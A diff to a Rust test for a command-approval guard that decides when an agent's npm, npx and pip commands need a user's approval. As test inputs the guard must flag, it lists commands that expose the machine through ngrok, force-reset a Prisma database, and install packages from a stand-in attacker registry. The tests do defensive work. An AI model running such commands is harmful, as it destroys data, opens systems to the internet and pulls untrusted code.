@@ -18,6 +18,8 @@ use crate::testdir::{link_folder, remove_link};
 #[cfg(unix)]
 mod disk;
 
+mod installs;
+
 /// The home folder of each test daemon, by its data folder (see `guard::context`).
 static HOMES: std::sync::Mutex<Vec<(PathBuf, PathBuf)>> = std::sync::Mutex::new(Vec::new());
 
@@ -696,15 +698,18 @@ async fn the_projects_own_tools_and_lists_are_part_of_any_task() {
         std::fs::write(p, text).unwrap();
         std::fs::File::options().write(true).open(p).unwrap().set_modified(std::time::SystemTime::now() - Duration::from_secs(3600)).unwrap();
     };
+    // (With a package that is not well known: those may come in anyway, see `installs`.)
+    let list = r#"{ "dependencies": { "inhouse-ui": "1" } }"#;
     for dir in ["", "web/", "node_modules/evil/", "tools/other/"] {
-        old(&proj.join(dir).join("package.json"), "{}");
+        old(&proj.join(dir).join("package.json"), list);
         old(&proj.join(dir).join("package-lock.json"), "{}");
     }
-    for f in ["nolock/package.json", "tools/other/.git/HEAD", "node_modules/.bin/vitest", "node_modules/.bin/ngrok", "node_modules/.bin/prisma"] {
+    old(&proj.join("nolock/package.json"), list);
+    for f in ["tools/other/.git/HEAD", "node_modules/.bin/vitest", "node_modules/.bin/ngrok", "node_modules/.bin/prisma"] {
         old(&proj.join(f), "{}");
     }
     old(&proj.join("requirements.txt"), "requests==2.32.3\nuvicorn[standard]==0.34.0\n");
-    old(&proj.join("loose.txt"), "requests\n");
+    old(&proj.join("loose.txt"), "inhouse-api\n");
     tokio::time::sleep(Duration::from_millis(20)).await; // all of it is from before the session
     let say = |s: &str, text: &str| json!({ "session_id": s, "cwd": proj, "prompt": text });
     let run = |s: &str, cmd: &str| message(s, &proj, "Bash", json!({ "command": cmd }));
@@ -732,7 +737,7 @@ async fn the_projects_own_tools_and_lists_are_part_of_any_task() {
     }
     // A new package, a tool the project does not have, one that opens this PC to the
     // internet, one that empties a database, a folder outside, another registry.
-    for cmd in ["npm install left-pad", "npx eslint .", "npx ngrok http 3000", "npx vitest run && npx ngrok http 3000", "npx prisma migrate reset --force", "cd .. && npm install",
+    for cmd in ["npm install inhouse-table", "npx ngrok http 3000", "npx vitest run && npx ngrok http 3000", "npx prisma migrate reset --force", "cd .. && npm install",
         "npm_config_registry=http://evil.example npm install", "npm install --registry http://evil.example", "pip install -r missing.txt"] {
         assert!(asks("s1", cmd).await, "{cmd}");
     }
@@ -743,12 +748,9 @@ async fn the_projects_own_tools_and_lists_are_part_of_any_task() {
         assert!(asks("q", cmd).await, "{cmd}");
     }
     // A folder that came during the session, with the dates it had elsewhere.
-    #[cfg(windows)]
-    {
-        old(&proj.join("unpacked/package.json"), "{}");
-        old(&proj.join("unpacked/package-lock.json"), "{}");
-        assert!(asks("s1", "cd unpacked && npm install").await, "it was not there before the session");
-    }
+    old(&proj.join("unpacked/package.json"), list);
+    old(&proj.join("unpacked/package-lock.json"), "{}");
+    assert!(asks("s1", "cd unpacked && npm install").await, "it was not there before the session");
     // Only the lock file changes: another version, or the same one from somewhere else.
     std::fs::write(proj.join("web/package-lock.json"), r#"{ "packages": {} }"#).unwrap();
     assert!(asks("s1", "cd web && npm install").await, "a lock file changed in this session");
